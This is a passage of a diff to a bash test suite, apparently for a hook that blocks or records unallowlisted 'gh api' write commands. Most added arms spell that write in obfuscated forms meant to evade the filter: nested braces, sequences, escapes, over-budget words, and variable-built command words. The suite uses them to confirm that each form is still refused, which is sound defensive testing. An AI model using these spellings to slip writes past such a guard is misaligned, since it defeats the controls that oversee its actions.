+          b"{a,}{b,}{c,}", b"x{a,b}{c,d}y{e,f}z", b"{{a,b},{c,d}}", b"{a,{b,{c,{d,e}}}}", b"{g\\h..}", b"{a..}", b"a..{b,c}"):
+    put("cx", "or", w)
 ' "${E007_N_R}/ng"
 /bin/cat > "${E007_N_R}/ng-eval.sh" <<'E007_NG_EVAL'
 set -euo pipefail
 readonly EGRESS_SENT=$'\001'
 . "$1"
 exec > "$3"
+EGRESS_BOVER=0; EGRESS_BOVERW=""
 for f in "$2"/w-* "$2"/../ng/g-*; do
   w="$(/bin/cat "$f"; printf x)"; w="${w%x}"
-  st=0; EGRESS_RV=(); EGRESS_RVN=0; EGRESS_RVCH=0; EGRESS_BW=(); egress_brace_words "$w" || st=$?
-  printf '== %s %s %s %s %s\n' "${f##*/}" "$st" "$EGRESS_RVN" "$EGRESS_RVCH" "${#EGRESS_BW[@]}"
-  [ "$st" -ne 0 ] || printf '%s\n' "${EGRESS_RV[@]}"
+  st=0; EGRESS_RV=(); EGRESS_RVN=0; EGRESS_RVCH=0; EGRESS_BW=(); EGRESS_BOVER=0; EGRESS_BCX_N=0; egress_brace_words "$w" || st=$?
+  printf '== %s %s %s %s %s %s\n' "${f##*/}" "$st" "$EGRESS_RVN" "$EGRESS_RVCH" "${#EGRESS_BW[@]}" "$EGRESS_BOVER"
+  [ "$st" -ne 0 ] || [ "$EGRESS_RVN" -eq 0 ] || printf '%s\n' "${EGRESS_RV[@]:0:$EGRESS_RVN}"
 done
 E007_NG_EVAL
 /bin/cat > "${E007_N_R}/ng-before.sh" <<'E007_NG_BEFORE'
@@ -4676,53 +5128,403 @@ E007_NG_BEFORE
 e007_ng_out() {
   LC_ALL="$2" /bin/bash "${E007_N_R}/ng-eval.sh" "$1" "${E007_N_R}/in" "$3"
 }
-E007_NG_M1="${E007_W_BASE}/ngm1"; e007_n_copy "$E007_NG_M1" '${#mid} - EGRESS_SPN )) -le 65536 ]' '${#mid} - EGRESS_SPN )) -lt 65536 ]'; _ng_ecw="$E007_N_CW"
+E007_NG_M1="${E007_W_BASE}/ngm1"; e007_n_copy "$E007_NG_M1" '(${#pre} + ${#post}) )) -le 65536 ]' '(${#pre} + ${#post}) )) -lt 65536 ]'; _ng_ecw="$E007_N_CW"
 E007_NG_M2="${E007_W_BASE}/ngm2"; e007_n_copy "$E007_NG_M2" '(${#pre} + ${#post})' '(${#pre})'; _ng_ecw="${_ng_ecw}${E007_N_CW}"
 E007_NG_M3="${E007_W_BASE}/ngm3"; e007_n_copy "$E007_NG_M3" '(${#pre} + ${#post})' '(${#post})'; _ng_ecw="${_ng_ecw}${E007_N_CW}"
 _ng_why=""; _ng_k=0; _ng_p=0
 if [ "$_ng_ecw" = 000 ]; then
-  e007_n_lift "$E007_W_SRC" "${E007_N_R}/ng-ship.sh" egress_split_at egress_brace_words
+  e007_n_lift "$E007_W_SRC" "${E007_N_R}/ng-ship.sh" egress_split_at readonly:EGRESS_BRACE_AWK egress_brace_cx egress_brace_words
   { e007_n_lift "$E007_W_SRC" "${E007_N_R}/ng-split.sh" egress_split_at; /bin/cat "${E007_N_R}/ng-split.sh" "${E007_N_R}/ng-before.sh"; } > "${E007_N_R}/ng-old.sh"
   for _ng_loc in en_US.UTF-8 C; do
     e007_ng_out "${E007_N_R}/ng-ship.sh" "$_ng_loc" "${E007_N_R}/ng-out-ship" || _ng_why="${_ng_why} [${_ng_loc}] the shipped step did not run;"
     e007_ng_out "${E007_N_R}/ng-old.sh" "$_ng_loc" "${E007_N_R}/ng-out-old" || _ng_why="${_ng_why} [${_ng_loc}] the code before did not run;"
-    # Within the bound: every record equal. Past it: the shipped step returns 1 with nothing built, the code before 0.
-    _ng_cmp="$(/usr/bin/python3 -c 'import sys
+    # Where the code before expanded: equal within the bound; past it, 1 with nothing built (K8-DUP). Where it
+    # did not and the step does: a declined sub-form, and the shell's own words wherever bash can be asked.
+    _ng_cmp="$(LC_ALL="$_ng_loc" /usr/bin/python3 -c 'import os, re, subprocess, sys
 def recs(p):
     out = {}; cur = None
     for line in open(p, "rb").read().split(b"\n"):
         if line.startswith(b"== "):
-            cur = line.split(b" ")[1]; out[cur] = [line]
-        elif cur is not None:
-            out[cur].append(line)
+            f = line.split(b" "); cur = f[1]; out[cur] = [f[2:], []]
+        elif cur is not None and line:
+            out[cur][1].append(line)
     return out
-a, b = recs(sys.argv[1]), recs(sys.argv[2]); bad = 0; past = 0
-for k in a:
+def word(k):
+    d = sys.argv[4] if k.startswith(b"w-") else sys.argv[3]
+    return open(os.path.join(d, k.decode()), "rb").read()
+a, b = recs(sys.argv[1]), recs(sys.argv[2]); bad = []; past = 0; eq = 0; new = 0; orc = 0
+cx = re.compile(rb"[\\$/\x01]|[.][.]")
+for k in sorted(a):
+    (ha, wa), (hb, wb) = a[k], b.get(k, [[b"?"], []])
     if k.startswith(b"g-past-"):
         past += 1
-        if not (a[k][0].split(b" ")[2:] == [b"1", b"0", b"0", b"0"] and b[k][0].split(b" ")[2] == b"0"):
-            bad += 1
-    elif a[k] != b.get(k):
-        bad += 1
-print("%d %d %d" % (len(a), past, bad))' "${E007_N_R}/ng-out-ship" "${E007_N_R}/ng-out-old")"
-    _ng_k="${_ng_cmp%% *}"; _ng_r="${_ng_cmp#* }"; _ng_p="${_ng_r%% *}"
-    [ "${_ng_r#* }" = 0 ] || _ng_why="${_ng_why} [${_ng_loc}] ${_ng_r#* } words differ from the code before where they must not;"
+        if not (ha[0] == b"1" and ha[3] == b"0" and ha[4] == b"0" and hb[0] == b"0"):
+            bad.append(k)
+        continue
+    if hb[0] == b"0":
+        if [ha[0], ha[1], wa] == [hb[0], hb[1], wb]:
+            eq += 1
+        else:
+            bad.append(k)
+        continue
+    if ha[0] != b"0":
+        continue
+    new += 1; w = word(k)
+    if not (cx.search(w) or w.count(b"{") >= 2 or ha[1] == b"0"):
+        bad.append(k); continue
+    if re.fullmatch(rb"[A-Za-z0-9{},./\\-]+", w) and (len(w) - len(w.rstrip(b"\\"))) % 2 == 0:
+        r = subprocess.run(["/bin/bash", "-c", "set -f; for x in " + w.decode() + "; do printf \"%s\\n\" \"$x\"; done"],
+                           capture_output=True, env=dict(os.environ, LC_ALL="C"))
+        if [re.sub(rb"\\(.)", rb"\1", x) for x in wa] != [x for x in r.stdout.split(b"\n") if x]:
+            bad.append(k)
+        orc += 1
+print("%d %d %d %d %d %d %s" % (len(a), past, eq, new, orc, len(bad), b",".join(bad[:4]).decode() or "-"))' \
+      "${E007_N_R}/ng-out-ship" "${E007_N_R}/ng-out-old" "${E007_N_R}/ng" "${E007_N_R}/in")"
+    read -r _ng_k _ng_p _ng_e _ng_n _ng_o _ng_b _ng_f <<< "$_ng_cmp"
+    [ "${_ng_b:-x}" = 0 ] || _ng_why="${_ng_why} [${_ng_loc}] ${_ng_b:-?} words read otherwise than the code before or the shell (first: ${_ng_f:-?});"
     for _ng_m in "$E007_NG_M1" "$E007_NG_M2" "$E007_NG_M3"; do
-      e007_n_lift "${_ng_m}/mut.sh" "${E007_N_R}/ng-near.sh" egress_split_at egress_brace_words
+      e007_n_lift "${_ng_m}/mut.sh" "${E007_N_R}/ng-near.sh" egress_split_at readonly:EGRESS_BRACE_AWK egress_brace_cx egress_brace_words
       e007_ng_out "${E007_N_R}/ng-near.sh" "$_ng_loc" "${E007_N_R}/ng-out-near" || true
       /usr/bin/cmp -s "${E007_N_R}/ng-out-ship" "${E007_N_R}/ng-out-near" \
         && _ng_why="${_ng_why} [${_ng_loc}] near miss ${_ng_m##*/} reads like the shipped step (the comparison cannot see a difference);"
     done
   done
-  [ "$_ng_k" -ge 150 ] && [ "$_ng_p" = 6 ] || _ng_why="${_ng_why} only ${_ng_k} words, ${_ng_p} of them past the bound, were read;"
+  { [ "${_ng_k:-0}" -ge 150 ] && [ "${_ng_p:-0}" = 6 ] && [ "${_ng_o:-0}" -ge 25 ]; } \
+    || _ng_why="${_ng_why} only ${_ng_k:-0} words, ${_ng_p:-0} of them past the bound and ${_ng_o:-0} asked of the shell, were read;"
 else
   _ng_why=" the near misses could not be built (${_ng_ecw}; 0 = built);"
 fi
 if [ -z "$_ng_why" ]; then
-  e007_d_pass "AC-E007-NG-EQ: the brace step equals the code before it on ${_ng_k} words and groups within its bound in UTF-8 and C, returns 1 and builds nothing on the ${_ng_p} past it, and three near misses at the bound each differ"
+  e007_d_pass "AC-E007-NG-EQ: the brace step equals the code before it on the ${_ng_e} of ${_ng_k} words and groups it expanded, expands ${_ng_n} it declined as the shell does where asked (${_ng_o}), in UTF-8 and C, and three near misses at the bound each differ"
+  e007_d_pass "AC-E007-K8-DUP: a group whose duplication term is past the bound — the prefix, the suffix or both carrying the shared text — is read as written, the step returning 1 and building nothing, on all ${_ng_p}, in UTF-8 and C"
 else
-  e007_d_fail "AC-E007-NG-EQ: the brace step equals the code before it within its bound, and reads a group past it as written" "$_ng_why"
+  e007_d_fail "AC-E007-NG-EQ: the brace step equals the code before it where that code expanded, and expands what it declined as the shell does" "$_ng_why"
+  e007_d_fail "AC-E007-K8-DUP: a group whose duplication term is past the bound is read as written" "$_ng_why"
 fi
+# -- K7 and K8: the brace step's sub-forms, its decline branches, its budget, and its cost --
+#
+# Each arm is read beside the plain write (K7-CTL) and names the shells that expand the form; a group at the
+# start of a command word is bash's alone, as zsh parses it as a group command. The sub-forms the step once
+# declined are expanded as the shell expands them; the branches whose every word keeps a brace, or that carry
+# no group, stay as written, which is what the shell runs; a group of only empty words leaves no word; and a
+# word whose expansion is past the per-word budget is read by its position. BR-DECL-NN walks the step's
+# branches in source order.
+e007_sp_arm "AC-E007-K7-CTL: the plain write the brace arms are read beside is refused on day one" \
+  "gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-NESTED: a group nested inside the group at the start of a command word (bash) is expanded, and the write it spells refused on day one" \
+  "{gh,{api,}} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-NESTED-FIRST: a group whose first word is itself a group (bash) is expanded, and the write it spells refused on day one" \
+  "{{gh,api},-X} POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-NESTED-READ: a nested group spelling a read (bash) stays allowed with no row" \
+  "{gh,{api,}} ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-SEQ: a letter sequence completing the verb (bash, zsh) is expanded, and the write refused on day one" \
+  "g{h..h} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-SEQ-LEAD: a letter sequence opening the verb (bash, zsh) is expanded, and the write refused on day one" \
+  "{g..g}h api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-SEQ-READ: an integer sequence in a read's path (bash, zsh) stays allowed with no row" \
+  "gh api repos/o/r/issues/{1..3}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-ESCAPE: a group carrying an escaped verb letter (bash) is expanded and the escape removed, and the write refused on day one" \
+  "{g\\h,api} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-ESCAPE-READ: the same group spelling a read (bash) stays allowed with no row" \
+  "{g\\h,api} ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-ALLEMPTY: a group of only empty words before the verb leaves no word, so the verb is the command word (bash), and the write is refused on day one" \
+  "{,} gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K7-ALLEMPTY-PREFIX: the same group behind a prefix word (bash) is recorded at the shipped phase and refused at enforce" \
+  "env {,} gh api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-ALLEMPTY-SUB: a group of only empty words before the subcommand (bash, zsh) leaves no word, and the write is refused on day one" \
+  "gh {,} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-ALLEMPTY-LAST: a group of only empty words with nothing after it runs nothing (bash) and is allowed with no row" \
+  "echo hi; {,}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-ALLEMPTY-READ: a group of only empty words before a read (bash) stays allowed with no row" \
+  "{,} gh api ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+
+# K7-BUDGET: twelve side-by-side two-word groups double the word twelve times, past the per-word budget of a
+# word this short; the word is read by its position, and the same shape with three groups is expanded.
+_k7_g="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 12; i++) printf "{a,b}" }')"
+e007_sp_arm "AC-E007-K7-BUDGET-HEAD: a word past the per-word budget at the command word (bash) is read as the verb with a write, and refused on day one" \
+  "{gh,api,-iH${_k7_g}} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K7-BUDGET-PREFIX: the same word behind a prefix word (bash, zsh) is recorded at the shipped phase and refused at enforce" \
+  "env {gh,api,-iH${_k7_g}} -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-BUDGET-OKPATH: the same word behind a prefix word, before an allowlisted path (bash, zsh), is allowed with no row" \
+  "env {gh,api,-iH${_k7_g}} -X POST ${E007_W_OK}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-BUDGET-SUB: a word past the budget at the subcommand (bash, zsh) is read as the subcommand with a write, and refused on day one" \
+  "gh {api,-iH${_k7_g}} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K7-BUDGET-FLAG: a flag word past the budget (bash, zsh) leaves the method undeterminable: recorded at the shipped phase and refused at enforce" \
+  "gh api ${E007_W_NO} {-iH${_k7_g},-X}" "shadow|method-undeterminable|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K7-BUDGET-METHOD: a method value past the budget (bash, zsh) leaves the method undeterminable: recorded at the shipped phase and refused at enforce" \
+  "gh api -X {POST,GET${_k7_g}} ${E007_W_NO}" "shadow|method-undeterminable|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-BUDGET-PATH: a read's path past the budget (bash, zsh) is read as written and allowed with no row" \
+  "gh api repos/o/r${_k7_g}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-BUDGET-UNDER: the same command word with three groups, within the budget (bash), is expanded, and its write refused on day one" \
+  "{gh,api,-iH{a,b}{a,b}{a,b}} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+
+# K7-RUNS: the brace program runs at most 32 times in one invocation of the hook, and a word with no comma and
+# no `..` is never handed to it. Escape-bearing words behind a prefix word are each read by the program; the
+# 33rd word it would read is read by its position instead, which at the head of a segment is the verb with a
+# write. A write spelled in a group past the bound is still recorded behind the prefix, as the copy without
+# the bound records it. Words holding a `${…}` span, a slash and a brace but no comma make no group and are
+# not counted, which the copy without the filter shows by refusing the same command. Each is followed by a
+# plain word, so no two expansion-bearing words stand together and the run-time determination spends none of
+# its own bound on them; CD-RUNS-PREFIX holds a run of them standing together.
+E007_K7_NR="${E007_W_BASE}/k7nr"; e007_w_copy "$E007_K7_NR" '/# bound: brace-runs$/d'
+E007_K7_NF="${E007_W_BASE}/k7nf"; e007_w_copy "$E007_K7_NF" '/# bound: no-group$/d'
+_k7_r32="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 32; i++) printf " {a\\,b}" }')"
+_k7_r33="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 33; i++) printf " {a\\,b}" }')"
+_k7_r40="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 40; i++) printf " {a\\,b}" }')"
+_k7_d60="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 60; i++) printf " ${HOME}/{a} y" }')"
+e007_sp_arm "AC-E007-K7-RUNS-EDGE: thirty-two escape-bearing words behind a prefix word and one at the head of the next segment (bash) are each read by the program, within the bound, and the command allowed with no row" \
+  "env x${_k7_r32} ; {a\\,b} x" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K7-RUNS-HEAD: one word more puts the head of the next segment past the bound; it is read as the verb with a write and refused on day one (bash; the declared over-reading of a command past the bound)" \
+  "env x${_k7_r33} ; {a\\,b} x" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_d_expect "AC-E007-K7-RUNS-HEAD-PAIR: through the copy without the run bound, the same command is allowed — so K7-RUNS-HEAD's refusal is the bound's" \
+  "$E007_K7_NR" enforce "env x${_k7_r33} ; {a\\,b} x" 0 0 0
+e007_sp_rowarm "AC-E007-K7-RUNS-PAST: a write spelled in an escape-bearing group past the bound behind a prefix word (bash) is still recorded at the shipped phase and refused at enforce — the bound never leaves a word as written" \
+  "env x${_k7_r40} {g\\h,api} -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|look-ahead" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K7-RUNS-NOGROUP: sixty words holding a \${…} span, a slash and a brace but no comma, each followed by a plain word, behind a prefix word, then an escape-bearing word at the head of the next segment (bash), are not counted, and the command is allowed with no row" \
+  "env x${_k7_d60} ; {a\\,b} x" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_d_expect "AC-E007-K7-RUNS-NOGROUP-PAIR: through the copy that hands every such word to the program, the same command is refused — so K7-RUNS-NOGROUP's allow is the filter's" \
+  "$E007_K7_NF" enforce "env x${_k7_d60} ; {a\\,b} x" 2 1 - 'BLOCK-EGRESS-007'
+
+# BR-DECL: the brace step's branches in source order — once twelve declines, now: 01 neutral; 02–07 expand;
+# 08–10 neutral, every word the shell makes keeping a brace or there being no group; 11 the bound; 12 drop.
+e007_sp_arm "AC-E007-BR-DECL-01: a command word with no brace group is left to the steps after it, and its plain write refused on day one" \
+  "gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-02: a group carrying a backslash (bash) is expanded, splitting only at unescaped commas, and the write refused on day one" \
+  "{g\\h,api} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-03: a group whose words carry a parameter expansion (bash) is expanded, its words keeping the expansion, which the run-time determination reads as the verb and its subcommand, and the write refused on day one" \
+  "{gh,api}\$NOPE -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-04: a group carrying a slash (bash) is expanded, and the write refused on day one" \
+  "{/usr/local/bin/gh,api} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-05: a sequence group (bash, zsh) is expanded, and the write refused on day one" \
+  "g{h..h} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-06: a group carrying a quoted word (bash) is expanded, the quoted word kept, and the write refused on day one, as its plain spelling is" \
+  "{gh,api,\" \"} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-06-PLAIN: the plain spelling of that argument vector is refused on day one" \
+  "gh api \" \" -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-07: a word holding a second group (bash) is expanded group by group, and the write refused on day one" \
+  "{{gh,api},-X} POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-07-SIDE: side-by-side groups that double every word make the verb its own subcommand (bash), so gh is not asked for a write; allowed with no row, as the plain spelling of that argument vector is" \
+  "{gh,api,-X,POST,${E007_W_NO}}{,}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-BR-DECL-07-SIDE-PLAIN: the plain spelling of that argument vector is allowed with no row" \
+  "gh gh api api -X -X POST POST ${E007_W_NO} ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-BR-DECL-08: a closing brace before the group keeps a brace in every word (bash, zsh), which runs no gh, so it stays allowed with no row" \
+  "}{gh,api} -X POST ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-BR-DECL-09: a second closing brace after the group keeps a brace in every word (bash), which runs no gh, so it stays allowed with no row" \
+  "{gh,api}} -X POST ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-BR-DECL-10: a brace pair with no comma is no group (bash), and the word that names no command stays allowed with no row" \
+  "{gh} api -X POST ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+_br_x="$(/usr/bin/awk 'BEGIN { s = "x"; while (length(s) < 33000) s = s s; printf "%s", substr(s, 1, 33000) }')"
+e007_sp_arm "AC-E007-BR-DECL-11: a group whose shared prefix puts its duplication term past the bound is read as written (bash, zsh), and an unlisted write in a later segment of the command is refused on day one" \
+  "${_br_x}{gh,api}; gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-BR-DECL-12: a group of only empty words (bash) leaves no word, the next is read as the command word, and the write refused on day one" \
+  "{,} gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+
+# CD: a command word or subcommand built at run time — the run-time determination. Each arm is read beside the
+# plain write (K7-CTL) and names the shells that run it. At the head of a segment a determined write is refused
+# on day one, as its plain spelling is; behind a prefix word it is recorded at the shipped phase and refused at
+# enforce; a read, a write to an allowlisted path, and an expansion-bearing command word before an ordinary
+# argument are unchanged. The copy without the determination admits the write forms with no record (the -OFF
+# pairs). Behind a verb the determination reads, the operands are read as written, so a method that arrives at
+# run time is recorded as a possible write, as it is behind the literal verb. A command whose command word and
+# subcommand both keep no literal text once their expansions are read as wildcards stays out of reach (residual
+# R-CD-NOTEXT): the determination declines the pair even where another word opens the fast path, which the
+# copy without that decline and with its fast path open shows by refusing it.
+E007_CD_OFF="${E007_W_BASE}/cdo"; e007_w_copy "$E007_CD_OFF" "$E007_W_X_NOCD"
+E007_CD_FA="${E007_W_BASE}/cdfa"; e007_w_copy "$E007_CD_FA" 's/^\( *\)case "\$egress_fq" in .*  # respell: fast-path$/\1egress_fast=gh  # respell: fast-path/'
+E007_CD_NB="${E007_W_BASE}/cdnb"; e007_w_copy "$E007_CD_NB" '/# bound: cd-runs$/d'
+e007_sp_arm "AC-E007-CD-TRAIL: an expansion trailing the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "gh\$x api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-BRACED: a braced expansion trailing the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "gh\${x} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-MID: an expansion inside the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "g\${x}h api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-QMID: a quoted expansion inside the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "g\"\$x\"h api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-DEFAULT: a default-value expansion as the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "\${x:-gh} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-NESTED: a default value holding a nested expansion (bash, zsh) is read as the verb, and the write refused on day one" \
+  "\${GH:-\${HOME}/bin/gh} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-VAR: a whole-word variable as the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "\$G api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-VAR-OFF: through the copy without the run-time determination, the same command is allowed with no row — so CD-VAR's refusal is the determination's" \
+  "\$G api -X POST ${E007_W_NO}" "$E007_CD_OFF" 0 0 0
+e007_sp_arm "AC-E007-CD-BVAR: a braced whole-word variable as the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "\${GH_BIN} api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-QVAR: a quoted whole-word variable as the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "\"\$GH\" api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-POS: a positional parameter as the command word (bash, zsh) is read as the verb, and the write refused on day one" \
+  "\$1 api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-ASSIGN: a variable assigned in an earlier segment of the same command (bash, zsh) is read as the verb, and the write refused on day one" \
+  "G=gh; \$G api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-ADJ: two adjacent expansions forming the command word (bash, zsh) are read as the verb, and the write refused on day one" \
+  "\$x\$y api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-PATH: an absolute path whose last element ends in an expansion (bash, zsh) is read as the verb, and the write refused on day one" \
+  "/usr/local/bin/gh\$x api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-GROUP: a brace group carrying an expansion (bash) is expanded, its words read as the verb and its subcommand, and the write refused on day one" \
+  "{gh,api}\$y -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-SUB-DEFAULT: a default-value expansion as the subcommand (bash, zsh) is read as the subcommand, and the write refused on day one" \
+  "gh \${s:-api} -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-SUB-MID: an expansion inside the subcommand (bash, zsh) is read as the subcommand, and the write refused on day one" \
+  "gh a\${s}pi -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-SUB-VAR: a whole-word variable as the subcommand (bash, zsh) is read as the subcommand, and the write refused on day one" \
+  "gh \$SUB -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-SUB-VAR-OFF: through the copy without the run-time determination, the same command is allowed with no row — so CD-SUB-VAR's refusal is the determination's" \
+  "gh \$SUB -X POST ${E007_W_NO}" "$E007_CD_OFF" 0 0 0
+e007_sp_rowarm "AC-E007-CD-PFX: an expansion trailing the command word behind a prefix word (bash, zsh) is recorded at the shipped phase and refused at enforce" \
+  "sudo gh\$x api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-CD-PFX-VAR: a whole-word variable command word behind a prefix word (bash, zsh) is recorded at the shipped phase and refused at enforce" \
+  "env \$G api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-CD-PFX-OPTRUN: a whole-word variable command word behind a prefix command's option run (bash, zsh) is found by the look-ahead's run-time determination, recorded at the shipped phase with pos look-ahead and refused at enforce" \
+  "env -u X \$GH api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|look-ahead" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-PFX-OPTRUN-OFF: through the copy without the run-time determination, the same command is allowed with no row" \
+  "env -u X \$GH api -X POST ${E007_W_NO}" "$E007_CD_OFF" 0 0 0
+e007_sp_rowarm "AC-E007-CD-PFX-SUB: a whole-word variable subcommand behind a prefix command's option run (bash, zsh) is found by the look-ahead, recorded at the shipped phase and refused at enforce" \
+  "env -u X gh \$SUB -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|look-ahead" "$E007_W_E" 2 1 0
+# Precision: reads, an allowlisted write, and expansion-bearing command words before ordinary arguments.
+e007_sp_arm "AC-E007-CD-READ: a whole-word variable command word in a read (bash, zsh) stays allowed with no row" \
+  "\$G api ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
